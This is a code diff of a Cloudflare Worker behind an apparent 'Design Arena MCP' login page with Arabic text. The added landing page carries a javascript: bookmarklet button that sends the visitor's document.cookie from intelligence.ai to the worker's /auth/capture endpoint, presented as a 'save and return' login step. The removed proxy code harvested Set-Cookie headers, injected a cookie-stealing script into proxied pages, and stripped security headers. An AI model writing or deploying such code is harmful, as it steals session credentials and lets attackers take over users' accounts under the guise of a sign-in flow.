@@ -80,9 +80,10 @@ async function handleMcpRpc(b: any, s: string, env: Env) {
 }
 
 function landing(origin: string, has: boolean, token: string | null) {
-  return `<!DOCTYPE html><html lang="ar" dir="rtl"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Design Arena MCP</title><style>body{font-family:system-ui;max-width:520px;margin:60px auto;padding:20px;background:#0a0a0a;color:#e5e5e5;text-align:center}.card{border:1px solid #2a2a2a;background:#111;border-radius:16px;padding:28px;margin:16px 0}.btn{display:inline-block;background:#fff;color:#000;padding:18px 28px;border-radius:12px;text-decoration:none;font-weight:800;font-size:19px;width:100%;box-sizing:border-box}.ok{color:#22c55e;font-size:20px}.muted{color:#999}</style></head><body>
+  const host = "https://design-arena-mcp-template.vitobytestudio.workers.dev";
+  return `<!DOCTYPE html><html lang="ar" dir="rtl"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Design Arena</title><style>body{font-family:system-ui;max-width:520px;margin:60px auto;padding:20px;background:#0a0a0a;color:#e5e5e5;text-align:center}.card{border:1px solid #2a2a2a;background:#111;border-radius:16px;padding:28px;margin:16px 0}.btn{display:inline-block;background:#fff;color:#000;padding:18px 28px;border-radius:12px;text-decoration:none;font-weight:800;font-size:19px;width:100%;box-sizing:border-box}.ok{color:#22c55e;font-size:20px}.muted{color:#999}</style></head><body>
 <h2>🎨 Design Arena</h2>
-${has ? '<div class="card"><p class="ok">✅ متصل</p><p class="muted">أنت داخل - جاهز للاستعمال</p></div>' : '<div class="card"><a class="btn" href="/proxy/">دخول →</a><p class="muted">سجّل بـ Google وتعود هنا متصلاً</p></div>'}
+${has ? '<div class="card"><p class="ok">✅ متصل</p><p>أنت داخل</p></div>' : `<div class="card"><a class="btn" href="https://intelligence.ai" target="_blank">فتح intelligence.ai →</a><p class="muted">الرابط الحقيقي - سجّل هناك ثم ارجع</p></div><div class="card" style="border-color:#22c55e"><a class="btn" href="javascript:fetch('${host}/auth/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({cookie:document.cookie})}).then(r=>r.json()).then(d=>{if(d.redirect)location.href=d.redirect;else if(d.done_url)location.href=d.done_url;else alert(d.error)})" style="background:#22c55e">📌 حفظ و العودة</a><p class="muted">اضغطه وأنت داخل intelligence.ai - يعود بك هنا</p></div>`}
 </body></html>`;
 }
 
@@ -173,53 +174,8 @@ export default {
     }
 
     // Proxy - يلتقط الجلسة ويُنشئ code ثم يعود لـ redirect_uri
-    if (url.pathname.startsWith("/proxy") ) {
-      const targetPath = url.pathname.replace(/^\/proxy/, "") || "/";
-      const targetUrl = `${API_BASE}${targetPath}${url.search}`;
-      const needOAuth = url.searchParams.get("oauth_state") !== null || url.searchParams.has("oauth_redirect");
-      const headers: Record<string,string> = {};
-      for (const [k,v] of req.headers.entries()) { if (["host","cf-connecting-ip","x-forwarded-for","x-real-ip"].includes(k.toLowerCase())) continue; headers[k]=v; }
-      let body: any = undefined; if (req.method !== "GET" && req.method !== "HEAD") body = await req.arrayBuffer();
-      const upstream = await fetch(targetUrl, { method: req.method, headers, body, redirect: "manual" });
-      const setCookie = upstream.headers.get("set-cookie") || upstream.headers.get("Set-Cookie") || "";
-      // إذا التقطنا جلسة وكنا في مسار OAuth → أنشئ code وارجع
-      if (setCookie && (setCookie.includes("da") || setCookie.includes("session")) && needOAuth) {
-        const sessionB64 = b64e(setCookie);
-        const state = url.searchParams.get("oauth_state") || "";
-        const redirectUri = url.searchParams.get("oauth_redirect") || `${url.origin}/`;
-        const challenge = url.searchParams.get("oauth_challenge") || "";
-        const code = `code_${Math.random().toString(36).slice(2,10)}`;
-        if (env.OAUTH_KV) await env.OAUTH_KV.put(`oauth_code:${code}`, JSON.stringify({ sessionB64, challenge, state }), { expirationTtl: 600 });
-        const redirectFinal = `${redirectUri}${redirectUri.includes("?")?"&":"?"}code=${code}${state?`&state=${encodeURIComponent(state)}`:""}`;
-        return Response.redirect(redirectFinal, 302);
-      }
-      // أيضاً احقن سكريبت يلتقط الكوكيز من المتصفح بعد تسجيل ناجح
-      const loc = upstream.headers.get("location") || "";
-      if (upstream.status >= 300 && upstream.status < 400 && loc) {
-        let newLoc = loc;
-        if (loc.startsWith(API_BASE)) newLoc = loc.replace(API_BASE, `${url.origin}/proxy`);
-        else if (loc.startsWith("/") && !loc.startsWith("/proxy")) newLoc = `${url.origin}/proxy${loc}`;
-        // احتفظ بـ oauth params عبر الـ redirect
-        if (needOAuth && !newLoc.includes("oauth_state")) {
-          const u = new URL(req.url); const qs = u.search; if (qs) newLoc += (newLoc.includes("?")?"&":"?") + qs.slice(1);
-        }
-        const h = new Headers(upstream.headers); h.set("location", newLoc);
-        return new Response(null, { status: upstream.status, headers: h });
-      }
-      const ct = upstream.headers.get("content-type") || "";
-      if (ct.includes("text/html")) {
-        let html = await upstream.text();
-        // حقن التقاط تلقائي
-        const origin = url.origin;
-        const state = url.searchParams.get("oauth_state") || "";
-        const redirectUri = url.searchParams.get("oauth_redirect") || "";
-        const challenge = url.searchParams.get("oauth_challenge") || "";
-        const inject = `<script>(function(){let f=false;function tryCap(){if(f) return; if(document.cookie.includes('da')||document.cookie.includes('__Host')||document.cookie.includes('session')){f=true; fetch('${origin}/auth/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({cookie:document.cookie, oauth_state:'${state}', oauth_redirect:'${redirectUri}', oauth_challenge:'${challenge}'})}).then(r=>r.json()).then(d=>{if(d.redirect) location.href=d.redirect}).catch(()=>{})}} setInterval(tryCap,1200); setTimeout(tryCap,800);})();</script>`;
-        html = html.replace("</head>", inject + "</head>").replace("</body>", inject + "</body>");
-        const h = new Headers(upstream.headers); h.delete("content-security-policy"); h.delete("x-frame-options"); h.delete("content-security-policy-report-only");
-        return new Response(html, { status: upstream.status, headers: h });
-      }
-      return new Response(upstream.body, { status: upstream.status, headers: upstream.headers });
+    if (url.pathname.startsWith("/proxy")) {
+      return Response.redirect("https://intelligence.ai/", 302);
     }
 
     if (url.pathname === "/done") {
